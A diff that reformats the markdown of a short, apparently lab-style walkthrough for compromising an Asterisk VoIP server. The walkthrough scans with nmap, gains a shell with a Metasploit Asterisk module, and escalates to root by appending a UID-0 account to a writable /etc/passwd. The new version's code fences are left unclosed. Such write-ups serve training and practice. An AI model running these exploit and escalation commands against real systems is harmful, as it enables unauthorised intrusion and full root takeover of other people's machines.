@@ -6,32 +6,27 @@
 Gain access to a vulnerable Asterisk VoIP server and escalate privileges to root.
 
 # Step 1: Scanning the Target
+- Scanned the system with nmap to identify open ports: 
 
-- Scanned the system with nmap to identify open ports:
-
-' bash
-' nmap -A -T4 <target_ip>
+```bash nmap -A -T4 <target_ip>
 
 - Found multiple services, including SSH (port 22), HTTP (port 80), and Asterisk (port 5060).
 
 # Step 2: Exploiting Asterisk VoIP
 
--Discovered the Asterisk server was running an outdated version that was vulnerable to remote code execution.
--Used an Asterisk-specific Metasploit module to gain a shell:
+- Discovered the Asterisk server was running an outdated version that was vulnerable to remote code execution.
+- Used an Asterisk-specific Metasploit module to gain a shell:
 
-' bash
-' msfconsole
-' use exploit/unix/asterisk/manager_exec
-' set RHOST <target_ip>
-' exploit
+```bash msfconsole
+```bash use exploit/unix/asterisk/manager_exec
+```bash set RHOST <target_ip>
+```bash exploit
 
 # Step 3: Privilege Escalation
+- Enumerated the system for local vulnerabilities and found a writable /etc/passwd file.
+- Added a new root user to the system by editing /etc/passwd:
 
--Enumerated the system for local vulnerabilities and found a writable /etc/passwd file.
--Added a new root user to the system by editing /etc/passwd:
-
-' bash
-' echo 'root2:x:0:0:root:/root:/bin/bash' >> /etc/passwd
+```bash echo 'root2:x:0:0:root:/root:/bin/bash' >> /etc/passwd
 
 - Logged in as the new root user.
 
